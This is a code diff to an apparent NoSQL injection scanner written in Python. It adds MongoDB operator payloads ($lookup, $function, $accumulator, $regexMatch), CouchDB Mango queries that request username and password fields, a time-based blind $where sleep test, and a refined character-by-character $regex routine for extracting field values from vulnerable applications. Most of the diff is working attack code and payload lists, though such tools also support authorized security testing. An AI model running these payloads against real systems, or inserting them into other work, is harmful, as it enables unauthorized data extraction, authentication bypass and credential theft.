@@ -24,8 +24,14 @@ import time
 import hashlib
 from typing import Dict, List, Optional, Tuple, Set, Any
 from dataclasses import dataclass, field
-from urllib.parse import urlparse, parse_qs, urlencode, urlunparse, quote
+from urllib.parse import urlparse, parse_qs, urlencode, urlunparse, urljoin, quote
 from loguru import logger
+
+try:
+    from bs4 import BeautifulSoup
+except ImportError:
+    BeautifulSoup = None
+    logger.warning("[NoSQL] bs4 not installed — auth bypass login-form detection disabled")
 
 
 # ──────────────────────────────────────────────────────────────────
@@ -148,7 +154,6 @@ JS_INJECTION_PAYLOADS = [
     "this.password.match(/.*/)",
     "function(){return true}",
     "1;sleep(5000)",                    # Time-based blind
-    "1;while(true){;}",                 # DoS probe (careful!)
 ]
 
 # ── JSON body operator injection ──
@@ -163,6 +168,26 @@ JSON_OPERATOR_PAYLOADS = [
     {"$in": ["admin", "root", "test"]},
     {"$where": "1"},
     {"$or": [{"x": 1}]},
+]
+
+# ── Advanced MongoDB injection ($lookup / $function / $accumulator) ──
+ADVANCED_MONGO_PAYLOADS = [
+    # $lookup — can read other collections (MongoDB 3.6+)
+    {"$lookup": {"from": "users", "localField": "_id", "foreignField": "_id", "as": "leaked"}},
+    # $function — server-side JS execution (MongoDB 4.4+)
+    {"$function": {"body": "function(){return true}", "args": [], "lang": "js"}},
+    # $accumulator — server-side JS in aggregation
+    {"$accumulator": {"init": "function(){return 0}", "accumulate": "function(s,v){return s+1}",
+                      "accumulateArgs": ["$_id"], "merge": "function(a,b){return a+b}", "lang": "js"}},
+    # $expr with $regexMatch
+    {"$expr": {"$regexMatch": {"input": "$password", "regex": ".*"}}},
+]
+
+# ── CouchDB Mango query injection ──
+COUCHDB_MANGO_PAYLOADS = [
+    {"selector": {"_id": {"$gt": None}}, "limit": 5},
+    {"selector": {"password": {"$regex": ".*"}}, "fields": ["_id", "username", "password"]},
+    {"selector": {"$or": [{"type": "user"}, {"role": "admin"}]}},
 ]
 
 
@@ -294,8 +319,8 @@ class NoSQLScanner:
                 if pat.search(combined):
                     return db
 
-        # Heuristic: ObjectId → MongoDB
-        if re.search(r'[0-9a-f]{24}', body):
+        # Heuristic: ObjectId → MongoDB (require word boundary to avoid matching UUIDs/hashes)
+        if re.search(r'\b[0-9a-f]{24}\b', body) and not re.search(r'[0-9a-f]{32}', body):
             return "mongodb"
 
         return ""
@@ -396,7 +421,7 @@ class NoSQLScanner:
                         # $ne="" should return different results than normal query
                         elif operator_suffix == "[$ne]":
                             body_diff = abs(len(body) - baseline_len)
-                            if body_diff > 200 and status == 200:
+                            if body_diff > 500 and status == 200:
                                 # Different content returned — operator was processed
                                 vuln_detected = True
                                 evidence = (f"Response diff with {operator_suffix}: "
@@ -491,7 +516,7 @@ class NoSQLScanner:
                         break
 
                     # Response changed significantly → operator was processed
-                    if body_diff > 200 and status == 200 and status == baseline_status:
+                    if body_diff > 500 and status == 200 and status == baseline_status:
                         results.append(NoSQLResult(
                             url=url,
                             parameter=pname,
@@ -539,6 +564,51 @@ class NoSQLScanner:
                     logger.debug(f"NoSQL/proxy exception: {e}")
                     continue
 
+        # Test advanced MongoDB payloads ($lookup, $function, $accumulator)
+        for adv_payload in ADVANCED_MONGO_PAYLOADS:
+            try:
+                test_body = dict(base_body)
+                test_body.update(adv_payload)
+                async with session.post(url, json=test_body, ssl=False,
+                                       timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                    body = await resp.text(errors='replace')
+                    status = resp.status
+
+                error_db = self._check_errors(body)
+                key = list(adv_payload.keys())[0]
+                # Error = the server tried to parse the operator (confirms MongoDB)
+                if error_db:
+                    results.append(NoSQLResult(
+                        url=url, parameter=key, vulnerable=True,
+                        nosql_type="operator", dbms=error_db,
+                        payload_used=json.dumps(adv_payload),
+                        evidence=f"Advanced {key} triggered {error_db} error",
+                        confidence=0.75, injection_point="json_body",
+                    ))
+                    break
+                # Significant response change = operator may have been executed
+                if abs(len(body) - baseline_len) > 500 and status == 200:
+                    results.append(NoSQLResult(
+                        url=url, parameter=key, vulnerable=True,
+                        nosql_type="operator", dbms="mongodb",
+                        payload_used=json.dumps(adv_payload),
+                        evidence=f"Advanced {key} changed response by {abs(len(body) - baseline_len)}b",
+                        confidence=0.65, injection_point="json_body", severity="critical",
+                    ))
+                    break
+            except Exception:
+                continue
+
+        # Test CouchDB Mango injection (if CouchDB detected or /_find endpoint exists)
+        if detected_db == "couchdb" or '/_find' in url or '/couchdb' in url.lower():
+            mango_results = await self._test_couchdb_mango(url, session)
+            results.extend(mango_results)
+
+        # Test time-based blind via $where sleep()
+        time_result = await self._test_time_blind(url, base_body, session)
+        if time_result:
+            results.append(time_result)
+
         return results
 
     # ──────────────────────────────────────────────────────────
@@ -552,7 +622,9 @@ class NoSQLScanner:
         results = []
 
         # Extract form action
-        from bs4 import BeautifulSoup
+        if BeautifulSoup is None:
+            logger.debug("[NoSQL] bs4 not available, skipping auth bypass")
+            return results
         try:
             soup = BeautifulSoup(html_body, 'html.parser')
         except Exception as e:
@@ -576,8 +648,6 @@ class NoSQLScanner:
 
         action = login_form.get('action', '')
         method = login_form.get('method', 'post').lower()
-        from urllib.parse import urljoin
-        action_url = urljoin(url, action) if action else url
 
         # Determine content type
         enctype = login_form.get('enctype', 'application/x-www-form-urlencoded')
@@ -664,6 +734,101 @@ class NoSQLScanner:
         return results
 
     # ──────────────────────────────────────────────────────────
+    # CouchDB Mango query injection
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_couchdb_mango(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[NoSQLResult]:
+        """Test CouchDB /_find Mango query injection."""
+        results = []
+        parsed = urlparse(url)
+        # Try /_find endpoint at current path and root
+        find_urls = []
+        if '/_find' in url:
+            find_urls.append(url)
+        else:
+            base = f"{parsed.scheme}://{parsed.netloc}"
+            find_urls.append(f"{base}/_find")
+            # Try with current path prefix (e.g. /dbname/_find)
+            path_parts = parsed.path.strip('/').split('/')
+            if path_parts and path_parts[0]:
+                find_urls.append(f"{base}/{path_parts[0]}/_find")
+
+        for find_url in find_urls:
+            for payload in COUCHDB_MANGO_PAYLOADS:
+                try:
+                    async with session.post(find_url, json=payload, ssl=False,
+                                           timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                           headers={"Content-Type": "application/json"}) as resp:
+                        body = await resp.text(errors='replace')
+                        status = resp.status
+
+                    if status == 200 and ('"docs"' in body or '"rows"' in body):
+                        results.append(NoSQLResult(
+                            url=find_url, parameter="_find",
+                            vulnerable=True, nosql_type="operator",
+                            dbms="couchdb",
+                            payload_used=json.dumps(payload),
+                            evidence=f"CouchDB Mango query returned docs at {find_url}",
+                            confidence=0.85, injection_point="json_body",
+                            severity="critical",
+                        ))
+                        return results  # One confirmation is enough
+                except Exception:
+                    continue
+        return results
+
+    # ──────────────────────────────────────────────────────────
+    # Time-based blind via $where sleep()
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_time_blind(
+        self, url: str, base_body: Dict, session: aiohttp.ClientSession,
+    ) -> Optional[NoSQLResult]:
+        """Time-based blind NoSQL injection via $where sleep()."""
+        sleep_ms = 3000
+        threshold = sleep_ms / 1000.0 * 0.8  # 80% of sleep time
+
+        # Fast baseline timing
+        try:
+            t0 = time.monotonic()
+            async with session.post(url, json=base_body, ssl=False,
+                                   timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                await resp.text(errors='replace')
+            baseline_time = time.monotonic() - t0
+        except Exception:
+            return None
+
+        # Test with sleep payload
+        sleep_body = dict(base_body)
+        sleep_body["$where"] = f"sleep({sleep_ms})"
+        try:
+            t0 = time.monotonic()
+            async with session.post(url, json=sleep_body, ssl=False,
+                                   timeout=aiohttp.ClientTimeout(total=max(self.timeout, 10))) as resp:
+                await resp.text(errors='replace')
+            elapsed = time.monotonic() - t0
+        except asyncio.TimeoutError:
+            # Timeout can also indicate sleep worked
+            elapsed = self.timeout
+        except Exception:
+            return None
+
+        time_diff = elapsed - baseline_time
+        if time_diff >= threshold:
+            return NoSQLResult(
+                url=url, parameter="$where",
+                vulnerable=True, nosql_type="time_blind",
+                dbms="mongodb",
+                payload_used=json.dumps({"$where": f"sleep({sleep_ms})"}),
+                evidence=f"Time-based blind: baseline={baseline_time:.1f}s, sleep={elapsed:.1f}s (diff={time_diff:.1f}s)",
+                confidence=0.8, injection_point="json_body",
+                severity="critical",
+            )
+        return None
+
+    # ──────────────────────────────────────────────────────────
     # Boolean-based blind NoSQL
     # ──────────────────────────────────────────────────────────
 
@@ -737,21 +902,69 @@ class NoSQLScanner:
         self, url: str, param: str, session: aiohttp.ClientSession,
         charset: str = "abcdefghijklmnopqrstuvwxyz0123456789",
         max_length: int = 32,
+        field_name: str = "",
     ) -> str:
-        """Extract a field value character by character using $regex blind."""
+        """Extract a field value character by character using $regex blind.
+        
+        Args:
+            param: The vulnerable HTTP parameter (used as injection point).
+            field_name: The MongoDB document field to extract. If empty,
+                        defaults to ``param`` (original behaviour).
+        """
+        # When a specific field_name is given we inject $regex on that field
+        # while keeping the main param satisfied with $ne (always-true).
+        target = field_name or param
         parsed = urlparse(url)
         params = parse_qs(parsed.query, keep_blank_values=True)
         extracted = ""
+
+        def _build_params(regex_value: str) -> dict:
+            """Build query params injecting $regex on *target* field."""
+            p = {k: (v[0] if isinstance(v, list) else v) for k, v in params.items()}
+            p[f"{target}[$regex]"] = regex_value
+            # Remove bare param if it clashes with operator-injected key
+            if target in p and target != f"{target}[$regex]":
+                del p[target]
+            # When extracting a *different* field, keep the original param
+            # satisfied with $ne (always-true condition).
+            if field_name and field_name != param:
+                p[f"{param}[$ne]"] = ""
+                if param in p:
+                    del p[param]
+            return p
+
+        # Establish true/false baselines first
+        try:
+            true_params = _build_params(".*")
+            true_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
+                                  parsed.params, urlencode(true_params), parsed.fragment))
+            async with session.get(true_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                true_body = await resp.text(errors='replace')
+                true_len = len(true_body)
+
+            false_params = _build_params("^impossible_val_xyz_99999$")
+            false_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
+                                   parsed.params, urlencode(false_params), parsed.fragment))
+            async with session.get(false_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                false_body = await resp.text(errors='replace')
+                false_len = len(false_body)
+        except Exception as e:
+            logger.debug(f"[NoSQL] Blind baseline failed: {e}")
+            return extracted
+
+        baseline_diff = abs(true_len - false_len)
+        if baseline_diff < 50:
+            logger.debug(f"[NoSQL] True/false baseline too similar ({baseline_diff}b) — blind not viable")
+            return extracted
 
         for pos in range(max_length):
             found_char = False
             for ch in charset:
                 test_regex = f"^{re.escape(extracted + ch)}"
                 try:
-                    test_params = {k: (v[0] if isinstance(v, list) else v) for k, v in params.items()}
-                    test_params[f"{param}[$regex]"] = test_regex
-                    if param in test_params:
-                        del test_params[param]
+                    test_params = _build_params(test_regex)
                     test_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
                                           parsed.params, urlencode(test_params), parsed.fragment))
 
@@ -759,10 +972,10 @@ class NoSQLScanner:
                                           timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
                         body = await resp.text(errors='replace')
 
-                    # "True" response means the char matches
-                    # You'd need to know what the "true" response looks like
-                    # (this is a simplified version)
-                    if len(body) > 1000:  # Assume larger response = match
+                    # Compare against true/false baselines — match = closer to true_len
+                    dist_to_true = abs(len(body) - true_len)
+                    dist_to_false = abs(len(body) - false_len)
+                    if dist_to_true < dist_to_false:
                         extracted += ch
                         found_char = True
                         logger.debug(f"[NoSQL] Extracted: {extracted}")
